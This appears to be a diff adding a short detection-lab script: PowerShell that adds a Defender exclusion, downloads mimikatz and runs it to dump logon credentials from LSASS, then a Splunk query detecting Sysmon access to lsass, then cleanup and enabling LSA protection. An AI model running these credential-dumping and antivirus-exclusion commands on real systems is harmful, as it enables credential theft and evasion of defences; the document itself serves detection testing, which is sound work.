@@ -1,0 +1,20 @@
+New-Item -ItemType Directory -Force -Path "C:\Temp\mk" | Out-Null
+Add-MpPreference -ExclusionPath "C:\Temp\mk"
+
+Invoke-WebRequest -Uri "https://github.com/gentilkiwi/mimikatz/releases/download/2.2.0-20220919/mimikatz_trunk.zip" -OutFile "C:\Temp\mk\mimikatz_trunk.zip"
+Expand-Archive -Path "C:\Temp\mk\mimikatz_trunk.zip" -DestinationPath "C:\Temp\mk" -Force
+Unblock-File "C:\Temp\mk\x64\mimikatz.exe"
+
+(Get-Date).ToUniversalTime().ToString('o')
+& "C:\Temp\mk\x64\mimikatz.exe" "privilege::debug" "token::elevate" "sekurlsa::logonpasswords" "exit"
+
+index=windows host=winendpoint source="WinEventLog:Microsoft-Windows-Sysmon/Operational" "<EventID>10</EventID>" "lsass.exe"
+| rex field=_raw "<EventRecordID>(?<EventRecordID>\d+)"
+| rex field=_raw "Name='SourceImage'>(?<SourceImage>[^<]+)"
+| rex field=_raw "Name='GrantedAccess'>(?<GrantedAccess>[^<]+)"
+| search SourceImage="*imikatz*"
+| table _time EventRecordID SourceImage GrantedAccess | sort 0 _time
+
+Remove-Item "C:\Temp\lsass_benign*.dmp","C:\Temp\mk" -Recurse -Force
+Set-MpPreference -DisableRealtimeMonitoring $false
+reg add HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v RunAsPPL /t REG_DWORD /d 2 /f
